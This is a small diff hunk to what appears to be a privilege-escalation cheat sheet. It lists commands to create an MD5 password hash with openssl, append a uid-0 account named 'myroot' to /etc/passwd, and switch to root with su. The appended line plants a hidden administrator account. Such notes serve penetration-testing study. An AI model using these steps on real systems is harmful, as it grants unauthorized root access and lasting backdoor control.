@@ -8,4 +8,5 @@
 * Create a MD5 password: `openssl passwd -1`
 * The password is "password": $1$NXsUWVax$kn/lKcdO5HebvVmbgSqTD1
 * Append to /etc/passwd: `myroot:$1$NXsUWVax$kn/lKcdO5HebvVmbgSqTD1:0:0:myroot:/root:/bin/bash`
+* login as root with password "password":  `su - root`
 
